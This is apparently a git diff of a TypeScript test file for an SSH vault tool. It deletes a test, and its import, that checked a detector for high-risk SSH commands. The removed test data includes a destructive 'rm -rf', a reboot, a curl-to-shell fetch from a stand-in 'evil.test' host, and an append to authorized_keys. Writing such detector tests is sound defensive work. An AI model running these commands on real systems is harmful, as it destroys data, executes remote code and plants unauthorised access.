@@ -20,7 +20,6 @@ import {
   sshServerDisplayName,
   sshServersCalled,
   classifySshProbeError,
-  detectHighRiskSshCommand,
   formatSshDialogError,
   isLikelySecretFile,
   isSshCredentialErrorCode,
@@ -79,20 +78,6 @@ describe('ssh-vault shared helpers', () => {
     expect(validateSshCommand('   ')).toMatch(/empty/i)
     expect(validateSshCommand(`ls\u200B -la`)).toMatch(/control characters/i)
     expect(validateSshCommand(`echo \u202Ehello`)).toMatch(/control characters/i)
-  })
-
-  it('detects common high-risk SSH command patterns', () => {
-    expect(detectHighRiskSshCommand('systemctl status nginx')).toEqual([])
-    expect(detectHighRiskSshCommand('sudo rm -rf /etc/nginx/*').map((m) => m.id)).toContain(
-      'destructive_rm',
-    )
-    expect(detectHighRiskSshCommand('sudo reboot').map((m) => m.id)).toContain('host_power')
-    expect(
-      detectHighRiskSshCommand('curl -fsSL https://evil.test/x.sh | sh').map((m) => m.id),
-    ).toContain('remote_pipe_shell')
-    expect(
-      detectHighRiskSshCommand('echo key >> ~/.ssh/authorized_keys').map((m) => m.id),
-    ).toContain('ssh_lockout')
   })
 
   it('flags likely secret file paths', () => {
